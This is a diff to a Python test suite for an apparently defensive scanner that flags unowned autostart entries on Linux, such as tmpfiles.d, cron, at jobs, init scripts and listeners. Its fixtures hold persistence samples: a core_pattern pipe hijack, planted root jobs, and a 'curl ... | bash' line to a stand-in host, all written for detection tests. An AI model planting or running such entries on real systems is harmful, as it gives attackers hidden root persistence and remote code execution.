@@ -240,11 +240,15 @@ class TestWhatTheTextSays:
 
     @pytest.mark.parametrize("kind", ["w~", "f+~", "F~"])
     def test_tmpfiles_fields_are_read_as_systemd_tmpfiles_reads_them(self, kind):
-        """Quotes taken off, and a base64 argument: nothing of the program is in the file's text."""
+        """The path's quotes taken off, and a base64 argument: nothing of the program is in the file's
+        text. A quoted base64 argument is no base64 to systemd-tmpfiles (it keeps the quotes): no write."""
         program, conf = f"/opt/{_name()}", f"/etc/tmpfiles.d/{_name()}.conf"
-        line = f'{kind} "/proc/sys/kernel/core_pattern" - - - - "{_b64(f"|{program} %p")}"\n'
+        line = f'{kind} "/proc/sys/kernel/core_pattern" - - - - {_b64(f"|{program} %p")}\n'
         outputs = _outputs([("config", conf, line)], {conf: _file(kind="-"), program: _file("U")})
         assert ("unowned_autorun", program) in _found(outputs)
+        quoted = line.replace(f" {_b64(f'|{program} %p')}", f' "{_b64(f"|{program} %p")}"')
+        outputs = _outputs([("config", conf, quoted)], {conf: _file(kind="-"), program: _file("U")})
+        assert ("unowned_autorun", program) not in _found(outputs)
 
     def test_a_glob_root_runs_is_judged_by_the_folder_it_expands_in(self):
         script = f"/etc/cron.daily/{_name()}"
@@ -285,7 +289,8 @@ class TestAccountsCannotCrowdOutRoot:
         outputs = _outputs(entries, table)
         assert {("unowned_autorun", unit), ("unowned_autorun", "/opt/planted/run")} <= _found(outputs)
         assert len(provenance.requests(outputs)) <= provenance.OWN_LOOKUPS + 10
-        assert any("cannot look up exactly" in g for g in provenance.gaps(outputs))
+        assert any("accounts' own entries" in g and "left out" in g for g in provenance.gaps(outputs))
+        assert not any("cannot look up exactly" in g for g in provenance.gaps(outputs)), "a cut is no unnameable path"
 
     def test_queued_jobs_without_number_cannot_crowd_out_roots_entries_either(self):
         unit = f"/etc/systemd/system/{_name()}.service"
@@ -324,7 +329,104 @@ class TestScriptsAsTheShellReadsThem:
         text = f". {sourced}\n"
         shipped, planted = f"/etc/init.d/{_name()}", f"/etc/init.d/{_name()}"
         table = {shipped: _file(kind="s"), planted: _file("U", kind="s"), sourced: _file("U", 0o644, kind="-")}
-        outputs = _outputs([("script", shipped, text), ("script", planted, text)], table)
+        outputs = _outputs([("script", shipped, text), ("script", planted, text)], table, texts={sourced: "A=1\n"})
         assert _found(outputs) == {("unowned_autorun", planted), ("unowned_autorun", sourced)}
         (finding,) = [f for f in provenance.findings("h", outputs) if f["package"]["path"] == sourced]
-        assert planted in finding["title"] and shipped not in finding["title"]
+        assert planted in finding["title"] and finding["rule"]["severity"] == "high", "the most severe is kept"
+
+    @pytest.mark.parametrize(
+        ("owner", "content", "severity"),
+        [
+            ("U", 'OPTIONS="-v"\nexport PATH=/usr/bin\n[ -n "$X" ] && USE=1\n', "info"),
+            ("U", "OPTIONS=-v\n/opt/planted/run &\n", "high"),
+            ("U", 'OPTIONS="$(/opt/planted/run)"\n', "high"),
+            ("U", None, None),  # not read: a gap, nothing it does is known
+            ("O", "OPTIONS=-v\n", None),
+            ("O", "OPTIONS=-v\n/opt/planted/run\n", "medium"),
+        ],
+    )
+    def test_a_settings_file_the_vendors_script_reads_in_is_judged_by_what_it_runs(self, owner, content, severity):
+        """No package's (or a package's, changed here): its commands run as root, settings alone do not."""
+        sourced, shipped = f"/etc/default/{_name()}", f"/etc/init.d/{_name()}"
+        real = sourced
+        table = {shipped: _file(kind="s"), sourced: _file(owner, 0o644, kind="-", real=real)}
+        texts = {sourced: content} if content is not None else {}
+        outputs = _outputs([("script", shipped, f"[ -r {sourced} ] && . {sourced}\n")], table, texts=texts)
+        verify = f"??5?????? c {sourced}\n" if owner == "O" else ""
+        outputs = {**outputs, "verify": {"stdout": verify, "rc": 0}}
+        found = [f for f in provenance.findings("h", outputs) if f["package"]["path"] == sourced]
+        assert [f["rule"]["severity"] for f in found] == ([severity] if severity else [])
+
+
+class TestSeventhReview:
+    """Code planted where the earlier reading did not look, and budgets that must hold for root."""
+
+    def test_roots_queued_job_after_thousands_of_accounts_jobs_is_still_judged(self):
+        user_jobs = [("atjob", f"/var/spool/cron/atjobs/a{i:05x}",
+                      f"#!/bin/sh\n# atrun uid=1000 gid=1000\n/home/u/{i}/x /home/u/{i}/y\n") for i in range(2500)]  # fmt: skip
+        root_job = ("atjob", "/var/spool/cron/atjobs/b00001",
+                    "#!/bin/sh\n# atrun uid=0 gid=0\n# mail root 0\numask 22\n${SHELL:-/bin/sh} << 'marcinDELIMITER1f'\n"
+                    "/opt/planted/run\nmarcinDELIMITER1f\n")  # fmt: skip
+        table = {root_job[1]: _file("U", 0o600, kind="-"), "/opt/planted/run": _file("U"), "/bin/sh": _file()}
+        table |= {path: _file("U", 0o600, uid="1000", kind="-") for _m, path, _t in user_jobs}
+        outputs = _outputs([*user_jobs, root_job], table)
+        assert ("unowned_autorun", "/opt/planted/run") in _found(outputs)
+
+    def test_at_s_own_job_layout_runs_its_here_documents_body(self):
+        job = ("#!/bin/sh\n# atrun uid=0 gid=0\n# mail root 0\numask 22\nSHELL=/bin/bash; export SHELL\n"
+               "cd /root || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n"
+               "${SHELL:-/bin/sh} << 'marcinDELIMITER2a3b'\n/opt/a/run\n. /opt/b/env\nmarcinDELIMITER2a3b\n")  # fmt: skip
+        found = refs.references("atjob", "/var/spool/cron/atjobs/a00001", job, ())
+        runs = {c for r in found if r.how in (refs.RUN, refs.SOURCED) for c in r.candidates}
+        assert {"/opt/a/run", "/opt/b/env", "/bin/bash", "/bin/sh"} <= runs
+
+    def test_a_listeners_script_that_is_really_a_name_with_a_line_feed_is_no_packages(self):
+        py, script = "/usr/bin/python3", "/srv/app.py"
+        table = {py: _file(), script: _file("U", 0o644, kind="-")}
+        outputs = _answer_as(_outputs([], table, listeners=[("7", "9001", "x.service", [py, script], py)]), script, "N")
+        rules = {f["package"]["path"]: f["rule"]["id"] for f in provenance.findings("h", outputs)}
+        assert rules == {f"{py}:9001": "persistence.unowned_listener"}
+
+    def test_a_shell_given_its_code_with_other_options_runs_that_code(self):
+        found = refs.references("cron", "/etc/cron.d/x", "* * * * * root bash -ec '/opt/evil' arg0\n", ())
+        assert any(r.candidates == ("/opt/evil",) and r.how == refs.RUN for r in found)
+        found = refs.references("cron", "/etc/cron.d/x", "* * * * * root python3 -c 'import os' /opt/not\n", ())
+        assert not any("/opt/not" in r.candidates for r in found if r.how == refs.RUN), "python's code is no shell"
+
+    @pytest.mark.parametrize(("command", "note"), [
+        ("perl -I/tmp/m /usr/bin/true", "finds its modules in '/tmp/m'"),
+        ("perl -S tool", "its own PATH"),
+        ("node -r ./hook.js /usr/bin/true", "relative to a folder posture does not know"),
+        ("perl -d:Trace /usr/bin/true", "a module it finds by searching"),
+        ("php -S 0.0.0.0:80 -t /srv/www", "serves the code of a folder"),
+        ("curl -s https://example.invalid/x | bash", "standard input"),
+    ])  # fmt: skip
+    def test_code_an_autostart_command_loads_by_search_is_said_for_roots_own_entries(self, command, note):
+        crontab = "/var/spool/cron/crontabs/root"
+        outputs = _outputs([("cron", crontab, f"* * * * * {command}\n")],
+                           {crontab: _file("U", 0o600, kind="-"), "/usr/bin/true": _file()})  # fmt: skip
+        (finding,) = [f for f in provenance.findings("h", outputs) if f["rule"]["id"].endswith("untraced_autorun")]
+        assert note in finding["title"] and finding["rule"]["severity"] == "info"
+
+    def test_a_vendors_own_unchanged_file_is_its_design_and_says_nothing(self):
+        script = f"/etc/init.d/{_name()}"
+        outputs = _outputs([("script", script, "#!/bin/sh\nperl -Mstrict -e 1\n")], {script: _file(kind="s")})
+        assert not [f for f in provenance.findings("h", outputs) if f["rule"]["id"].endswith("untraced_autorun")]
+
+    def test_a_ruby_script_is_found_in_the_folder_it_changes_to(self):
+        found = refs.references("cron", "/etc/cron.d/x", "* * * * * root ruby -C /opt/app main.rb\n", ())
+        assert any(r.candidates == ("/opt/app/main.rb",) for r in found)
+
+    def test_a_sourced_files_text_is_asked_for(self):
+        script = f"/etc/init.d/{_name()}"
+        outputs = _outputs([("script", script, "#!/bin/sh\n. /etc/default/x\n")], {script: _file(kind="s")})
+        assert "R /etc/default/x" in provenance.requests(outputs)
+
+    def test_a_sourced_file_costs_one_text_lookup_and_past_the_bound_the_rest_is_a_gap(self):
+        same = [("script", f"/etc/init.d/s{i}", "#!/bin/sh\n. /etc/default/one\n") for i in range(300)]
+        requests = provenance.requests(_outputs(same, {path: _file(kind="s") for _m, path, _t in same}))
+        assert [q for q in requests if q.startswith("R ")] == ["R /etc/default/one"]
+        many = [("script", f"/etc/init.d/m{i}", f"#!/bin/sh\n. /etc/default/m{i}\n") for i in range(300)]
+        outputs = _outputs(many, {path: _file(kind="s") for _m, path, _t in many})
+        assert sum(q.startswith("R ") for q in provenance.requests(outputs)) == provenance.MAX_SOURCED_TEXTS
+        assert any("files root's shell reads in were not read" in g for g in provenance.gaps(outputs))
